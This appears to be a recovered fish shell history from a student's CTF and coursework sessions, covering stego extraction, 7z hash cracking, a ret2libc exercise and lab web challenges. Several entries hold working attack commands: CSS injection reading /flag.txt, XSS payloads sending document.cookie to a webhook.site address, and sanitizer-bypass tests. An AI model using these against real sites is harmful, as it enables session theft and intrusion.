+20336	fish	2026-04-12 03:12:12.000000 UTC	binwalk -e ClassBestie.png	yaml	yes	0x7f0903a653fd
+20336	fish	2026-04-12 03:12:46.000000 UTC	file 29	yaml	yes	0x7f0903a65451
+20336	fish	2026-04-12 03:12:50.000000 UTC	file 29.zlib	yaml	yes	0x7f0903a65485
+20336	fish	2026-04-12 03:13:26.000000 UTC	zlib-flate -uncompress < input.z > output	yaml	yes	0x7f0903a654c3
+20336	fish	2026-04-12 03:13:57.000000 UTC	openssl zlib -d < 29.zlib > output	yaml	yes	0x7f0903a65507
+20336	fish	2026-04-12 03:14:30.000000 UTC	file output	yaml	yes	0x7f0903a65544
+20336	fish	2026-04-12 03:14:33.000000 UTC	cat output	yaml	yes	0x7f0903a65580
+20336	fish	2026-04-12 03:14:38.000000 UTC	strings output	yaml	yes	0x7f0903a655bb
+20336	fish	2026-04-12 03:14:55.000000 UTC	binwalk output	yaml	yes	0x7f0903a655fa
+20336	fish	2026-04-12 03:15:50.000000 UTC	strings output | head 100	yaml	yes	0x7f0903a65639
+20336	fish	2026-04-12 03:15:55.000000 UTC	strings output | head -100	yaml	yes	0x7f0903a65683
+20336	fish	2026-04-12 03:16:32.000000 UTC	rm output	yaml	yes	0x7f0903a656ce
+20336	fish	2026-04-12 03:17:00.000000 UTC	cd _ClassBestie.png.extracted/	yaml	yes	0x7f0903a65708
+20336	fish	2026-04-12 03:18:08.000000 UTC	cd..	yaml	yes	0x7f0903a6576c
+20336	fish	2026-04-12 03:19:11.000000 UTC	binwalk MrPicklesSleeping.jpg	yaml	yes	0x7f0903a6578b
+20336	fish	2026-04-12 03:19:17.000000 UTC	binwalk ClassBestie.png	yaml	yes	0x7f0903a657e8
+20336	fish	2026-04-12 03:19:37.000000 UTC	# Check the actual binwalk extracted file
+file _ClassBestie.png.extracted/29.zlib
+xxd _ClassBestie.png.extracted/29.zlib | head -20
+strings _ClassBestie.png.extracted/29.zlib	yaml	yes	0x7f0903a65839
+20336	fish	2026-04-12 03:20:09.000000 UTC	# Check the actual binwalk extracted file
+file _ClassBestie.png.extracted/29.zlib	yaml	yes	0x7f0903a65989
+20336	fish	2026-04-12 03:20:18.000000 UTC	# Check the actual binwalk extracted file
+file _ClassBestie.png.extracted/29.zlib
+xxd _ClassBestie.png.extracted/29.zlib | head -20	yaml	yes	0x7f0903a65a28
+20336	fish	2026-04-12 03:20:42.000000 UTC	python3 -c "
+import zlib
+with open('_ClassBestie.png.extracted/29.zlib', 'rb') as f:
+    data = f.read()
+result = zlib.decompress(data)
+with open('decompressed.bin', 'wb') as f:
+    f.write(result)
+print(f'Decompressed {len(result)} bytes')
+print(result[:500])
+"	yaml	yes	0x7f0903a65b23
+20336	fish	2026-04-12 03:21:19.000000 UTC	python3 -c "
+import zlib
+with open('_ClassBestie.png.extracted/29.zlib', 'rb') as f:
+    data = f.read()
+result = zlib.decompress(data, -15)
+with open('decompressed.bin', 'wb') as f:
+    f.write(result)
+print(f'Decompressed {len(result)} bytes')
+print(result[:500])
+"	yaml	yes	0x7f0903a65c4d
+20336	fish	2026-04-12 03:21:49.000000 UTC	python3 -c "
+import zlib
+with open('_ClassBestie.png.extracted/29.zlib', 'rb') as f:
+    data = f.read()
+
+d = zlib.decompressobj(-15)
+try:
+    result = d.decompress(data)
+    result += d.flush()
+except zlib.error as e:
+    result = d.decompress(data[:d.unconsumed_tail and len(data)])
+    print(f'Partial decompression: {e}')
+
+with open('decompressed.bin', 'wb') as f:
+    f.write(result)
+print(f'Decompressed {len(result)} bytes')
+print(result[:500])
+"	yaml	yes	0x7f0903a65d7c
+20336	fish	2026-04-12 03:22:51.000000 UTC	sudo dnf install libpng
+pngcheck -v to-upload/ClassBestie.png 2>&1 | grep -i -E 'text|comment|meta|chunk'	yaml	yes	0x7f0903a65f6d
+20336	fish	2026-04-12 03:23:24.000000 UTC	pngcheck -v ClassBestie.png 2>&1 | grep -i -E 'text|comment|meta|chunk'	yaml	yes	0x7f0903a65ff2
+20336	fish	2026-04-12 03:25:49.000000 UTC	python3 -c "
+with open('ClassBestie.png', 'rb') as f:
+    data = f.read()
+iend = data.find(b'IEND')
+end = iend + 8  # IEND + CRC
+print(f'PNG ends at: {end} (0x{end:x})')
+print(f'File size: {len(data)}')
+print(f'Extra bytes: {len(data) - end}')
+extra = data[end:]
+print(f'Extra data preview: {extra[:200]}')
+with open('appended.bin', 'wb') as f:
+    f.write(extra)
+"	yaml	yes	0x7f0903a66073
+20336	fish	2026-04-12 03:27:00.000000 UTC	open MrPicklesSleeping.jpg	yaml	yes	0x7f0903a66207
+20336	fish	2026-04-12 03:27:39.000000 UTC	rm try.py	yaml	yes	0x7f0903a66261
+20336	fish	2026-04-12 03:27:41.000000 UTC	vim try.py	yaml	yes	0x7f0903a6629b
+20336	fish	2026-04-12 03:27:46.000000 UTC	python3 try.py	yaml	yes	0x7f0903a662c0
+20336	fish	2026-04-12 03:27:54.000000 UTC	ls~/john/run/john --wordlist=custom.txt 7z.hash	yaml	yes	0x7f0903a662ff
+20336	fish	2026-04-12 03:27:57.000000 UTC	~/john/run/john --wordlist=custom.txt 7z.hash	yaml	yes	0x7f0903a66360
+20336	fish	2026-04-12 03:32:08.000000 UTC	# Combine your custom words with rockyou
+cat custom.txt ~/Downloads/rockyou.txt > combined.txt
+
+# Or use john's rules to mutate rockyou
+~/john/run/john --format=7z --wordlist=~/Downloads/rockyou.txt --rules=Jumbo 7z.hash	yaml	yes	0x7f0903a663bf
+20336	fish	2026-04-12 03:32:20.000000 UTC	# Combine your custom words with rockyou
+cat custom.txt ~/Downloads/rockyou.txt > combined.txt
+
+# Or use john's rules to mutate rockyou
+~/john/run/john --format=7z --wordlist=/usr/braiden/Downloads/rockyou.txt --rules=Jumbo 7z.hash	yaml	yes	0x7f0903a66500
+20336	fish	2026-04-12 03:32:58.000000 UTC	# Combine your custom words with rockyou
+cat custom.txt ~/Downloads/rockyou.txt > combined.txt
+
+# Or use john's rules to mutate rockyou
+~/john/run/john --format=7z --wordlist=/home/braidenames/Downloads/rockyou.txt --rules=Jumbo 7z.hash	yaml	yes	0x7f0903a6664c
+20336	fish	2026-04-12 03:35:17.000000 UTC	# Combine your custom words with rockyou
+cat custom.txt ~/Downloads/rockyou.txt > combined.txt
+
+# Or use john's rules to mutate rockyou
+~/john/run/john --format=7z --wordlist=combined.txt--rules=Jumbo 7z.hash	yaml	yes	0x7f0903a6679d
+20336	fish	2026-04-12 03:35:22.000000 UTC	# Combine your custom words with rockyou
+cat custom.txt ~/Downloads/rockyou.txt > combined.txt
+
+# Or use john's rules to mutate rockyou
+~/john/run/john --format=7z --wordlist=combined.txt --rules=Jumbo 7z.hash	yaml	yes	0x7f0903a668d2
+20336	fish	2026-04-14 14:29:52.000000 UTC	cd C	yaml	yes	0x7f0903a66a08
+20336	fish	2026-04-14 14:33:00.000000 UTC	cat pwnIot_console.py	yaml	yes	0x7f0903a66a27
+20336	fish	2026-04-15 18:26:55.000000 UTC	gdb iot_console_hardened	yaml	yes	0x7f0903a66a78
+20336	fish	2026-04-15 18:36:09.000000 UTC	gdb iot_console	yaml	yes	0x7f0903a66acf
+20336	fish	2026-04-16 13:44:04.000000 UTC	cd CyberGroupProject/	yaml	yes	0x7f0903a66b14
+20336	fish	2026-04-16 13:46:21.000000 UTC	cd Videos/	yaml	yes	0x7f0903a66b66
+20336	fish	2026-04-16 13:46:26.000000 UTC	cd Screencasts/	yaml	yes	0x7f0903a66ba2
+20336	fish	2026-04-16 13:59:56.000000 UTC	gcc -o iot_console_hardened iot_console.c -fstack-protector-all -D_FORTIFY_SOURCE=2 -pie -fPIE -Wformat -Wformat-security -O2	yaml	yes	0x7f0903a66be8
+20336	fish	2026-04-16 14:05:33.000000 UTC	./iot_console	yaml	yes	0x7f0903a66cb8
+20336	fish	2026-04-20 17:59:58.000000 UTC	git clone https://github.com/braidena/cse5280-space-carving-bames2024.git	yaml	yes	0x7f0903a66ce0
+20336	fish	2026-04-20 18:00:03.000000 UTC	cd cse5280-space-carving-bames2024/	yaml	yes	0x7f0903a66d44
+20336	fish	2026-04-20 18:04:30.000000 UTC	git commit -m "readme"	yaml	yes	0x7f0903a66db2
+20336	fish	2026-04-21 15:01:36.000000 UTC	cd CTFChallenges/	yaml	yes	0x7f0903a66de3
+20336	fish	2026-04-21 15:01:39.000000 UTC	cd ret2libc/	yaml	yes	0x7f0903a66e2d
+20336	fish	2026-04-21 15:17:37.000000 UTC	checksec --file=vulnerableConsole	yaml	yes	0x7f0903a66e6d
+20336	fish	2026-04-21 15:25:05.000000 UTC	ROPgadget --binary vulnerableConsole | grep "leave ; ret"	yaml	yes	0x7f0903a66ea9
+20336	fish	2026-04-21 15:46:34.000000 UTC	./vulnerableConsole	yaml	yes	0x7f0903a66f1e
+20336	fish	2026-04-21 16:45:57.000000 UTC	clera	yaml	yes	0x7f0903a66f4c
+20336	fish	2026-04-21 16:46:00.000000 UTC	python3 pwnLibC.py	yaml	yes	0x7f0903a66f6c
+20336	fish	2026-04-21 17:07:06.000000 UTC	jupyter subcommand	yaml	yes	0x7f0903a66fb3
+20336	fish	2026-04-21 17:07:10.000000 UTC	jupyter rub	yaml	yes	0x7f0903a66fe0
+20336	fish	2026-04-21 17:07:11.000000 UTC	jupyter run	yaml	yes	0x7f0903a67006
+20336	fish	2026-04-21 17:07:20.000000 UTC	s	yaml	yes	0x7f0903a6702c
+20336	fish	2026-04-21 17:08:44.000000 UTC	pip install notebook	yaml	yes	0x7f0903a67048
+20336	fish	2026-04-21 17:09:10.000000 UTC	jupyter CSE5280_VisualHull_SpaceCarving.ipynb	yaml	yes	0x7f0903a67077
+20336	fish	2026-04-21 17:09:20.000000 UTC	jupyter	yaml	yes	0x7f0903a670f4
+20336	fish	2026-04-21 17:12:08.000000 UTC	pip install open3d	yaml	yes	0x7f0903a67116
+20336	fish	2026-04-21 17:12:44.000000 UTC	sudo dnf install python3-devel python3-pip git gcc gcc-c++ \
+     cmake ninja-build mesa-libGL mesa-libEGL \
+     libXrender libXext freeglut-devel	yaml	yes	0x7f0903a67143
+20336	fish	2026-04-21 17:13:48.000000 UTC	sudo dnf install curl ca-certificates   # if not already present
+
+pip install fvcore iopath
+pip install "git+https://github.com/facebookresearch/pytorch3d.git"	yaml	yes	0x7f0903a671f5
+20336	fish	2026-04-21 17:14:56.000000 UTC	source ~/venvs/cse5280/bin/activate
+which python   # should show something like /home/yourname/venvs/cse5280/bin/python	yaml	yes	0x7f0903a672b2
+20336	fish	2026-04-21 17:15:21.000000 UTC	python3 -m venv ~/venvs/cse5280
+source ~/venvs/cse5280/bin/activate
+pip install --upgrade pip wheel setuptools	yaml	yes	0x7f0903a67345
+20336	fish	2026-04-21 17:16:05.000000 UTC	# Install Python 3.11
+sudo dnf install python3.11 python3.11-devel
+
+# Create venv with Python 3.11 explicitly
+python3.11 -m venv ~/venvs/cse5280
+
+# Activate (fish syntax)
+source ~/venvs/cse5280/bin/activate.fish
+
+# Confirm you're in the venv — should show venv path
+which python
+python --version   # should say 3.11.x	yaml	yes	0x7f0903a673d0
+20336	fish	2026-04-21 17:16:29.000000 UTC	pip install --upgrade pip "setuptools<82" wheel
+pip install torch torchvision --index-url https://download.pytorch.org/whl/cpu
+pip install fvcore iopath
+pip install "git+https://github.com/facebookresearch/pytorch3d.git"
+pip install open3d scikit-image imageio tqdm colorama matplotlib numpy opencv-python jupyter	yaml	yes	0x7f0903a6757c
+20336	fish	2026-04-21 17:20:14.000000 UTC	python -c "import pytorch3d; print(pytorch3d.__version__)"	yaml	yes	0x7f0903a676d4
+20336	fish	2026-04-21 17:20:24.000000 UTC	pip install "git+https://github.com/facebookresearch/pytorch3d.git" 2>&1 | tail -30	yaml	yes	0x7f0903a67729
+20336	fish	2026-04-21 17:20:58.000000 UTC	python -c "import torch; print(torch.__version__)"	yaml	yes	0x7f0903a67797
+20336	fish	2026-04-21 17:21:03.000000 UTC	pip install torch torchvision --index-url https://download.pytorch.org/whl/cpu	yaml	yes	0x7f0903a677e4
+20336	fish	2026-04-21 17:21:08.000000 UTC	pip install "git+https://github.com/facebookresearch/pytorch3d.git"	yaml	yes	0x7f0903a6784d
+20336	fish	2026-04-21 17:27:16.000000 UTC	PYTHONPATH=(python -c "import site; print(site.getsitepackages()[0])") \
+pip install "git+https://github.com/facebookresearch/pytorch3d.git"	yaml	yes	0x7f0903a678ab
+20336	fish	2026-04-21 17:29:09.000000 UTC	source ~/venvs/cse5280/bin/activate.fish	yaml	yes	0x7f0903a67954
+20336	fish	2026-04-21 17:29:10.000000 UTC	# Install Miniforge (lightweight conda)
+curl -L https://github.com/conda-forge/miniforge/releases/latest/download/Miniforge3-Linux-x86_64.sh -o miniforge.sh
+bash miniforge.sh
+# Accept license, say yes to init, then restart terminal
+
+# Create environment
+conda create -n cse5280 python=3.11 -y
+conda activate cse5280
+
+# Install PyTorch + PyTorch3D pre-built
+conda install pytorch torchvision cpuonly -c pytorch -y
+conda install pytorch3d -c pytorch3d -y
+
+# Install everything else
+pip install open3d scikit-image imageio tqdm colorama matplotlib opencv-python jupyter	yaml	yes	0x7f0903a679c8
+20336	fish	2026-04-21 17:30:05.000000 UTC	jupyter-notebook	yaml	yes	0x7f0903a67c27
+20336	fish	2026-04-21 17:31:24.000000 UTC	# Create environment
+conda create -n cse5280 python=3.11 -y
+conda activate cse5280
+
+# Install PyTorch + PyTorch3D pre-built
+conda install pytorch torchvision cpuonly -c pytorch -y
+conda install pytorch3d -c pytorch3d -y
+
+# Install everything else
+pip install open3d scikit-image imageio tqdm colorama matplotlib opencv-python jupyter	yaml	yes	0x7f0903a67c52
+20336	fish	2026-04-21 17:31:57.000000 UTC	conda init	yaml	yes	0x7f0903a67dc3
+20336	fish	2026-04-21 17:32:03.000000 UTC	conda activate cse5280	yaml	yes	0x7f0903a67de8
+20336	fish	2026-04-21 17:32:11.000000 UTC	# Install PyTorch + PyTorch3D pre-built
+conda install pytorch torchvision cpuonly -c pytorch -y
+conda install pytorch3d -c pytorch3d -y
+
+# Install everything else
+pip install open3d scikit-image imageio tqdm colorama matplotlib opencv-python jupyter	yaml	yes	0x7f0903a67e19
+20336	fish	2026-04-21 17:33:20.000000 UTC	jupyter notebook	yaml	yes	0x7f0903a67f32
+20336	fish	2026-04-21 18:10:12.000000 UTC	cp ~/Downloads/CSE5280_VisualHull_SpaceCarving.ipynb Repos/cse5280-space-carving-bames2024/	yaml	yes	0x7f0903a67f5d
+20336	fish	2026-04-21 18:10:23.000000 UTC	cd Repos/cse5280-space-carving-bames2024/	yaml	yes	0x7f0903a68041
+20336	fish	2026-04-21 18:10:46.000000 UTC	git commit -m "Redid notbook, used the provided examples as a base"	yaml	yes	0x7f0903a680bb
+20336	fish	2026-04-23 13:54:33.000000 UTC	# Refresh the metadata from the Linux Vendor Firmware Service
+fwupdmgr refresh
+
+# Check if there are any updates for your laptop or the HDMI card
+fwupdmgr get-updates
+
+# Apply any found updates
+fwupdmgr update	yaml	yes	0x7f0903a68119
+20336	fish	2026-04-23 13:55:06.000000 UTC	dmesg -w	yaml	yes	0x7f0903a6820c
+20336	fish	2026-04-23 14:02:42.000000 UTC	sudo dmesg -w	yaml	yes	0x7f0903a6822f
+20336	fish	2026-04-23 14:06:35.000000 UTC	sudo fwupdmgr get-updates	yaml	yes	0x7f0903a68257
+20336	fish	2026-04-23 14:06:56.000000 UTC	cat /sys/class/dmi/id/bios_version	yaml	yes	0x7f0903a6828b
+20336	fish	2026-04-23 14:07:50.000000 UTC	ls /sys/class/typec/	yaml	yes	0x7f0903a682f6
+20336	fish	2026-04-23 14:08:12.000000 UTC	cd /sys/class/typec	yaml	yes	0x7f0903a68346
+20336	fish	2026-04-23 14:08:14.000000 UTC	grep . /sys/class/typec/port*/connector_type	yaml	yes	0x7f0903a68394
+20336	fish	2026-04-24 16:52:52.000000 UTC	cd NCL.rep/	yaml	yes	0x7f0903a683ec
+20336	fish	2026-04-24 16:53:08.000000 UTC	rm -rf NCL	yaml	yes	0x7f0903a6842a
+20336	fish	2026-04-24 16:53:17.000000 UTC	mkdir NCL	yaml	yes	0x7f0903a68462
+20336	fish	2026-04-24 18:12:46.000000 UTC	whois 157.230.113.40	yaml	yes	0x7f0903a68486
+20336	fish	2026-04-24 18:13:00.000000 UTC	whois 157.230.113.40 | grep origin	yaml	yes	0x7f0903a684b5
+20336	fish	2026-04-24 18:27:06.000000 UTC	mv ~/Downloads/malware-x64 ./	yaml	yes	0x7f0903a684f2
+20336	fish	2026-04-24 18:27:08.000000 UTC	file malware-x64	yaml	yes	0x7f0903a6855a
+20336	fish	2026-04-24 18:27:30.000000 UTC	checksec malware-x64	yaml	yes	0x7f0903a685a0
+20336	fish	2026-04-24 18:27:35.000000 UTC	checksec --file=malware-x64	yaml	yes	0x7f0903a685ea
+20336	fish	2026-04-24 18:30:22.000000 UTC	chmod +x malware-x64	yaml	yes	0x7f0903a68620
+20336	fish	2026-04-24 18:30:27.000000 UTC	./malware-x64 SKY-MTEO-2459	yaml	yes	0x7f0903a6866a
+20336	fish	2026-04-24 18:30:35.000000 UTC	./malware-x64 Ap	yaml	yes	0x7f0903a686a0
+20336	fish	2026-04-24 18:41:31.000000 UTC	./malware-x64 555	yaml	yes	0x7f0903a686cb
+20336	fish	2026-04-24 18:41:34.000000 UTC	Apples	yaml	yes	0x7f0903a686f7
+20336	fish	2026-04-24 18:42:07.000000 UTC	gdb ./malware-x64	yaml	yes	0x7f0903a68718
+20336	fish	2026-04-24 18:50:02.000000 UTC	man strcspn	yaml	yes	0x7f0903a68761
+20336	fish	2026-04-24 22:40:35.000000 UTC	ip route	yaml	yes	0x7f0903a68787
+20336	fish	2026-04-24 22:43:01.000000 UTC	nmcli general status	yaml	yes	0x7f0903a687aa
+20336	fish	2026-04-24 22:47:17.000000 UTC	nmcli networking off	yaml	yes	0x7f0903a687d9
+20336	fish	2026-04-24 22:47:28.000000 UTC	nmcli networking on	yaml	yes	0x7f0903a68808
+20336	fish	2026-04-25 01:36:55.000000 UTC	./malware-x64	yaml	yes	0x7f0903a68836
+20336	fish	2026-04-25 01:36:57.000000 UTC	./malware-x64 1	yaml	yes	0x7f0903a6885e
+20336	fish	2026-04-25 01:37:28.000000 UTC	hexdump malware-x64	yaml	yes	0x7f0903a68888
+20336	fish	2026-04-25 02:16:43.000000 UTC	strings malware-x64	yaml	yes	0x7f0903a688d1
+20336	fish	2026-04-25 19:24:33.000000 UTC	SKY-MTEO-2459	yaml	yes	0x7f0903a6891a
+20336	fish	2026-04-25 19:24:35.000000 UTC	./malware-x64 0	yaml	yes	0x7f0903a68942
+20336	fish	2026-04-25 19:50:18.000000 UTC	curl -s "https://0060bce3f4c427721d4791c669d4232f-stylish.web.cityinthe.cloud/robots.txt"
+curl -s "https://0060bce3f4c427721d4791c669d4232f-stylish.web.cityinthe.cloud/sitemap.xml"	yaml	yes	0x7f0903a6896c
+20336	fish	2026-04-25 19:50:32.000000 UTC	curl -s "https://0060bce3f4c427721d4791c669d4232f-stylish.web.cityinthe.cloud/"	yaml	yes	0x7f0903a68a3c
+20336	fish	2026-04-25 19:51:06.000000 UTC	curl -s "https://0060bce3f4c427721d4791c669d4232f-stylish.web.cityinthe.cloud/" > htmlSource.txt	yaml	yes	0x7f0903a68aa6
+20336	fish	2026-04-25 19:51:10.000000 UTC	cat htmlSource.txt	yaml	yes	0x7f0903a68b21
+20336	fish	2026-04-25 19:51:18.000000 UTC	curl -sI "https://0060bce3f4c427721d4791c669d4232f-stylish.web.cityinthe.cloud/"	yaml	yes	0x7f0903a68b6c
+20336	fish	2026-04-25 19:52:37.000000 UTC	# Get the theme-playground page
+curl -s "https://0060bce3f4c427721d4791c669d4232f-stylish.web.cityinthe.cloud/theme-playground"
+
+# Also check if there are JS source map files
+curl -s "https://0060bce3f4c427721d4791c669d4232f-stylish.web.cityinthe.cloud/theme-playground" -I	yaml	yes	0x7f0903a68bd7
+20336	fish	2026-04-25 19:53:15.000000 UTC	curl -s "https://0060bce3f4c427721d4791c669d4232f-stylish.web.cityinthe.cloud/theme-playground" > themeplayground.txt	yaml	yes	0x7f0903a68d07
+20336	fish	2026-04-25 19:53:22.000000 UTC	curl -s "https://0060bce3f4c427721d4791c669d4232f-stylish.web.cityinthe.cloud/theme-playground" -I	yaml	yes	0x7f0903a68d97
+20336	fish	2026-04-25 19:53:32.000000 UTC	curl -s "https://0060bce3f4c427721d4791c669d4232f-stylish.web.cityinthe.cloud/theme-playground" | grep -oE '(src|href)="[^"]*"'	yaml	yes	0x7f0903a68e14
+20336	fish	2026-04-25 19:56:49.000000 UTC	curl -s "https://0060bce3f4c427721d4791c669d4232f-stylish.web.cityinthe.cloud/js/main.js"	yaml	yes	0x7f0903a68eae
+20336	fish	2026-04-25 19:57:06.000000 UTC	curl -s "https://0060bce3f4c427721d4791c669d4232f-stylish.web.cityinthe.cloud/update-css"	yaml	yes	0x7f0903a68f22
+20336	fish	2026-04-25 19:58:10.000000 UTC	curl -s -X POST "https://0060bce3f4c427721d4791c669d4232f-stylish.web.cityinthe.cloud/update-css" \
+  -H "Content-Type: text/css" \
+  -d '"body { --flag: `require(\"fs\").readFileSync(\"/flag.txt\", \"utf8\")`; }"'	yaml	yes	0x7f0903a68f96
+20336	fish	2026-04-25 19:59:54.000000 UTC	curl -s -X POST "https://0060bce3f4c427721d4791c669d4232f-stylish.web.cityinthe.cloud/update-css" \
+  -H "Content-Type: text/css" \
+  --data-raw 'body { color: red; }'	yaml	yes	0x7f0903a69091
+20336	fish	2026-04-25 20:00:02.000000 UTC	curl -s "https://0060bce3f4c427721d4791c669d4232f-stylish.web.cityinthe.cloud/update-css"
+curl -s "https://0060bce3f4c427721d4791c669d4232f-stylish.web.cityinthe.cloud/update-css"	yaml	yes	0x7f0903a69157
+20336	fish	2026-04-25 20:00:24.000000 UTC	curl -s -X POST "https://0060bce3f4c427721d4791c669d4232f-stylish.web.cityinthe.cloud/update-css" \
+  -H "Content-Type: text/css" \
+  --data-raw 'body { --flag: `require("fs").readFileSync("/flag.txt", "utf8")`; }'	yaml	yes	0x7f0903a69226
+20336	fish	2026-04-25 20:00:34.000000 UTC	curl -s -X POST "https://0060bce3f4c427721d4791c669d4232f-stylish.web.cityinthe.cloud/update-css" \
+  -H "Content-Type: text/css" \
+  --data-raw '@import (inline) "/flag.txt";'	yaml	yes	0x7f0903a6931b
+20336	fish	2026-04-25 20:01:18.000000 UTC	rm htmlSource.txt	yaml	yes	0x7f0903a693ea
+20336	fish	2026-04-25 20:01:20.000000 UTC	rm themeplayground.txt	yaml	yes	0x7f0903a69434
+20336	fish	2026-04-25 20:10:32.000000 UTC	sh	yaml	yes	0x7f0903a69488
+20336	fish	2026-04-25 20:11:03.000000 UTC	# Test without -s to see raw errors
+curl -v "https://69ed1d775cfd77f6380cd2db-80.gateway.cityinthe.cloud/api/register" 2>&1 | head -30
+
+# Also try the original port
+curl -v "https://69ed1d775cfd77f6380cd2db-8000.gateway.cityinthe.cloud/" 2>&1 | head -30	yaml	yes	0x7f0903a694a5
+20336	fish	2026-04-25 20:11:55.000000 UTC	curl -v "https://69ed1d775cfd77f6380cd2db-8000.gateway.cityinthe.cloud/" 2>&1	yaml	yes	0x7f0903a695c1
+20336	fish	2026-04-25 20:12:12.000000 UTC	# Grab the main page and look for API_BASE hints
+curl -s "https://69ed1d775cfd77f6380cd2db-8000.gateway.cityinthe.cloud/" | grep -i "api\|base\|url\|port"
+
+# Fetch the main.js the page loads
+curl -s "https://69ed1d775cfd77f6380cd2db-8000.gateway.cityinthe.cloud/static/main.js" | head -5	yaml	yes	0x7f0903a69629
+20336	fish	2026-04-25 20:14:38.000000 UTC	curl -v -X POST "https://69ed1d775cfd77f6380cd2db-80.gateway.cityinthe.cloud/api/register" \
+  -H "Content-Type: application/json" \
+  -d '{"username":"admin","password":"pw123"}' 2>&1	yaml	yes	0x7f0903a6976a
+20336	fish	2026-04-25 20:14:52.000000 UTC	# Try hitting /api/register directly on the 8000 host
+curl -v -X POST "https://69ed1d775cfd77f6380cd2db-8000.gateway.cityinthe.cloud/api/register" \
+  -H "Content-Type: application/json" \
+  -d '{"username":"testuser","password":"pw123"}' 2>&1	yaml	yes	0x7f0903a69841
+20336	fish	2026-04-25 20:22:06.000000 UTC	# See what routes exist on the main site
+curl -s "https://69ed1d775cfd77f6380cd2db-8000.gateway.cityinthe.cloud/bot" 
+curl -s "https://69ed1d775cfd77f6380cd2db-8000.gateway.cityinthe.cloud/submit"
+curl -s "https://69ed1d775cfd77f6380cd2db-8000.gateway.cityinthe.cloud/report"	yaml	yes	0x7f0903a69954
+20336	fish	2026-04-25 20:24:52.000000 UTC	# Get your base64 webhook prefix (replace with your real webhook.site URL)
+echo -n "https://webhook.site/YOUR-ID-HERE?c=" | base64	yaml	yes	0x7f0903a69a85
+20336	fish	2026-04-25 20:30:10.000000 UTC	curl	yaml	yes	0x7f0903a69b23
+20336	fish	2026-04-25 20:35:12.000000 UTC	vim /tmp/try.sh	yaml	yes	0x7f0903a69b42
+20336	fish	2026-04-25 20:35:30.000000 UTC	bash /tmp/try.sh	yaml	yes	0x7f0903a69b6c
+20336	fish	2026-04-25 20:46:48.000000 UTC	chmod +x /tmp/try2.sh	yaml	yes	0x7f0903a69bb2
+20336	fish	2026-04-25 20:46:54.000000 UTC	/tmp/try2.sh	yaml	yes	0x7f0903a69bfe
+20336	fish	2026-04-25 20:47:48.000000 UTC	vim /tmp/try2.sh	yaml	yes	0x7f0903a69c25
+20336	fish	2026-04-25 20:47:56.000000 UTC	bash /tmp/try2.sh	yaml	yes	0x7f0903a69c50
+20336	fish	2026-04-25 20:48:18.000000 UTC	set BASE "https://69ed1d775cfd77f6380cd2db-80.gateway.cityinthe.cloud"
+set TOKEN "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImhhY2tlcjIiLCJpYXQiOjE3NzcxNDg3NTV9.Q0esn2ZC3ROHxUMVm6oVKnijhKQIOf3S0NZX-53gOFk"
+
+# Find bot UI path
+for P in /bot /report /admin /visit /submit
+echo -n "$P: "
+curl -s -o /dev/null -w "%{http_code}\n" \
+    "https://69ed1d775cfd77f6380cd2db-8000.gateway.cityinthe.cloud$P"
+end	yaml	yes	0x7f0903a69c98
+20336	fish	2026-04-25 20:50:07.000000 UTC	# Check what the 3002 port actually returns
+curl -sv "https://69ed1d775cfd77f6380cd2db-3002.gateway.cityinthe.cloud/" 2>&1 | tail -20
+
+# Also check if bot is behind a /bot path on 8000
+curl -sv "https://69ed1d775cfd77f6380cd2db-8000.gateway.cityinthe.cloud/bot" 2>&1 | tail -10	yaml	yes	0x7f0903a69e59
+20336	fish	2026-04-25 20:51:33.000000 UTC	set WEBHOOK "https://webhook.site/171140a2-8124-459b-b8b6-d22ae96a7374"
+
+curl -s -X POST "$BASE/api/notes" \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TOKEN" \
+  -d "{\"title\":\"{body}\",\"body\":\"\$'<img src=x onerror=fetch('$WEBHOOK?c='+document.cookie)>\"}"	yaml	yes	0x7f0903a69f8d
+20336	fish	2026-04-25 21:12:59.000000 UTC	set WEBHOOK "171140a2-8124-459b-b8b6-d22ae96a7374"  # Get this from https://webhook.site
+
+# Create the XSS note
+curl -X POST "$BASE/api/notes" \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TOKEN" \
+  -d "{\"title\":\"{body}\",\"body\":\"\$'<script>fetch('$WEBHOOK?flag='+document.cookie)</script>\"}"	yaml	yes	0x7f0903a6a0da
+20336	fish	2026-04-25 21:13:58.000000 UTC	python3 -c "
+import json
+payload = {
+    'title': '{body}',
+    'body': \"\$'<script>fetch('https://webhook.site/171140a2-8124-459b-b8b6-d22ae96a7374?flag='+document.cookie)</script>\"
+}
+print(json.dumps(payload))
+" > /tmp/payload.json
+
+cat /tmp/payload.json  # verify it looks right first	yaml	yes	0x7f0903a6a24c
+20336	fish	2026-04-25 21:14:50.000000 UTC	curl -X POST "$BASE/api/notes" \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TOKEN" \
+  --data @/tmp/payload.json	yaml	yes	0x7f0903a6a3b5
+20336	fish	2026-04-25 21:20:41.000000 UTC	# Submit to bot (try both ports)
+curl -X POST "https://69ed1d775cfd77f6380cd2db-3002.gateway.cityinthe.cloud/" \
+  -d "url=c84a8953-d0c3-4bfc-9eff-0c561b2fc899"
+
+# Or if it takes a full URL:
+curl -X POST "https://69ed1d775cfd77f6380cd2db-3002.gateway.cityinthe.cloud/" \
+  -d "url=http://localhost/api/notes/c84a8953-d0c3-4bfc-9eff-0c561b2fc899/view"	yaml	yes	0x7f0903a6a460
+20336	fish	2026-04-25 21:36:49.000000 UTC	cd /tmp/dp-jsdom24
+node -e "
+const DOMPurify = require('./node_modules/isomorphic-dompurify/dist/index.js');
+
+// Try: encode </noscript> in ways regex might miss
+const tests = [
+  '<noscript><p id=\"<\\/noscript><img onerror=alert(1)>\">',  // backslash-escaped /
+  '<noscript><svg><p id=\"</noscript><img onerror=alert(1)>\">',  // namespace switch
+  '<noscript><p id=\"&#60;/noscript&#62;<img onerror=alert(1)>\">',  // entities
+];
+tests.forEach((t,i) => console.log(i+1, DOMPurify.sanitize(t)));
+"	yaml	yes	0x7f0903a6a5e1
+20336	fish	2026-04-25 23:06:10.000000 UTC	vim /tmp/try3.sh	yaml	yes	0x7f0903a6a803
+20336	fish	2026-04-25 23:06:22.000000 UTC	bash /tmp/try3.sh	yaml	yes	0x7f0903a6a82e
+20336	fish	2026-04-25 23:17:11.000000 UTC	gdb malware-x64	yaml	yes	0x7f0903a6a876
